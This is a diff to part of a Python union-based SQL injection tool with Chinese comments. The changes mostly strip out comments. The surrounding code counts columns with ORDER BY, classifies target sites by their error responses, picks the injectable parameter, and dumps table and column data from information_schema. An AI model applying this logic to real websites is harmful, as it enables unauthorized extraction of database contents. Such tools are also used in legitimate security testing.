@@ -67,7 +67,7 @@ error_keywords = (
     "warning: mysqli",
 )
 
-# information_schema 是 mysql 自带的元数据库，表和列的信息都在里面
+
 information_schema_tables = "information_schema.tables"
 information_schema_columns = "information_schema.columns"
 
@@ -90,19 +90,9 @@ data_expression_template = (
 
 
 class unioninjection(sql_injection):
-    """先用 order by 数出列数，再用 union 取表名、列名和数据。
-
-    继承 sqli_blind.SQLInjection，复用它的：
-        - session / _get()      发请求
-        - get_params_name()     找参数名
-        - log_info() 等         打日志
-    本类只负责 union 注入自己的流程。
-    """
 
     # 站点类型：a / b / c / a/b；探测前是 None
     site_type = None
-
-    # 注入类型：这个类做的是联合注入
     injection_type = "联合注入"
 
     def action(self, dump=False):
@@ -136,7 +126,6 @@ class unioninjection(sql_injection):
             ]
 
             if dump:
-                # 接着取数据：表名和列名都已经知道了，直接交给 get_data()
                 for table, table_columns in result.items():
                     if not table_columns:
                         continue
@@ -157,7 +146,7 @@ class unioninjection(sql_injection):
             return self.target_param
         parameter_names = self.get_params_name()
         self.target_param = parameter_names[0]
-        if len(parameter_names) > 1:  # 内置函数 len()：判断是否不止一个参数
+        if len(parameter_names) > 1:
             self.log_warning(
                 f"url/post 里有多个参数 {parameter_names}，默认只用第一个 {self.target_param}"
             )
@@ -201,7 +190,6 @@ class unioninjection(sql_injection):
         valid_keyword = bool(self.keyword) and self.keyword in valid_response.text
         invalid_keyword = bool(self.keyword) and self.keyword in invalid_response.text
 
-        # 情况一：合法不报错、非法报错 → 报错可用，再按 keyword 细分 a / b
         if not valid_error and invalid_error:
             if valid_keyword and not invalid_keyword:
                 self.site_type = "a"
@@ -220,7 +208,6 @@ class unioninjection(sql_injection):
                 )
             return "error"
 
-        # 情况二：两边都不报错，只能靠页面数据差异 → c 类
         if not valid_error and not invalid_error:
             if valid_keyword and not invalid_keyword:
                 self.site_type = "c"
@@ -231,7 +218,6 @@ class unioninjection(sql_injection):
             self.log_error("[-] 两边都不报错，keyword 也没有差异，判断不出站点类型")
             return None
 
-        # 情况三：合法页反而报错，或两边都报错 → 不符合 a/b/c
         self.log_error("[-] order by 1 与 order by 500 的响应不符合 a / b / c 任一类型")
         return None
 
